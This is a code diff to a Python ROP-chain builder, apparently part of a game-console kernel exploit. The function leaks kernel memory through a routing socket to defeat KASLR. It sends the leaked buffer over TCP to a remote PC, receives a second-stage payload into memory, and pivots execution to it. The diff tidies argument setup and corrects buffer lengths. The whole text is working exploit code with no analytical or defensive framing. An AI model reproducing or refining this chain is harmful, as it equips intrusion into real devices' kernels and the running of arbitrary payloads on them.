@@ -15,31 +15,29 @@ def build_kaslr_leak(N, LC, LK_base, base, conn_fd_addr, payload_dest):
 
     # ── Route socket via raw LK_SOCKET syscall ──
     # LK_SOCKET(domain, type, proto) — 3 args only, no Sony wrapper
-    r.pop_rdi(AF_ROUTE)   # domain = 17
-    r.pop_rsi(SOCK_RAW)   # type = 3
-    r.pop_rdx(0)          # protocol = 0
+    r.set_args(AF_ROUTE, SOCK_RAW, 0)
     r.call_lk('socket')
 
     s_w = r.store_slot()
     s_r = r.store_slot()
 
-    # write(route_fd, rtm_buf, 0x237)
+    # write(route_fd, rtm_buf, 0x1EF)
     t_w = r.target()
     r.pop_rdi(0)
+    r.pop_rdx(0x1EF)
     rsi_w = r.pos() + 8
     r.pop_rsi(0)
-    r.pop_rdx(0x1EF)
     r.call_lk('write')
 
     # usleep(100ms) — let kernel process the route lookup
     r.sleep(100000)
 
-    # read(route_fd, rtm_buf, 0x237) — same buffer
+    # read(route_fd, rtm_buf, 0x1EF) — same buffer
     t_r = r.target()
     r.pop_rdi(0)
+    r.pop_rdx(0x1EF)
     rsi_r = r.pos() + 8
     r.pop_rsi(0)
-    r.pop_rdx(0x1EF)
     r.call_lk('read')
 
     r.link(s_w, t_w); r.link(s_r, t_r)
@@ -52,25 +50,21 @@ def build_kaslr_leak(N, LC, LK_base, base, conn_fd_addr, payload_dest):
     # ── memcpy conn_fd → tcp_write fd slot ──
     r.nop()  # align memcpy to even index
     mcpy1_dst = r.pos() + 8
-    r.pop_rdi(0)              # dst (patched below)
-    r.pop_rsi(conn_fd_addr)   # src = where payload stored conn_fd
-    r.pop_rdx(8)
+    r.set_args(0, conn_fd_addr, 8)
     r.call_n(N_PLT_MEMCPY)
 
     # ── memcpy conn_fd → tcp_read fd slot ──
     r.nop()
     mcpy2_dst = r.pos() + 8
-    r.pop_rdi(0)
-    r.pop_rsi(conn_fd_addr)
-    r.pop_rdx(8)
+    r.set_args(0, conn_fd_addr, 8)
     r.call_n(N_PLT_MEMCPY)
 
-    # ── write(conn_fd, rtm_buf, 0x237) → send full leak buffer to PC ──
+    # ── write(conn_fd, rtm_buf, 0x1EF) → send full leak buffer to PC ──
     tcp_w_fd = r.target()
     r.pop_rdi(0)              # fd (patched by memcpy1)
+    r.pop_rdx(0x1EF)
     rsi_send = r.pos() + 8
     r.pop_rsi(0)              # → rtm_buf (leaked data)
-    r.pop_rdx(0x1EF)
     r.call_lk('write')
 
     # ── usleep(5s) → ensure TCP delivers full payload ──
@@ -80,9 +74,9 @@ def build_kaslr_leak(N, LC, LK_base, base, conn_fd_addr, payload_dest):
     r.nop()
     tcp_r_fd = r.target()
     r.pop_rdi(0)              # fd (patched by memcpy2)
+    r.pop_rdx(0x8000)
     rsi_recv = r.pos() + 8
     r.pop_rsi(0)              # → payload_dest (payload destination)
-    r.pop_rdx(0x8000)
     r.call_lk('read')
 
     # pivot to payload
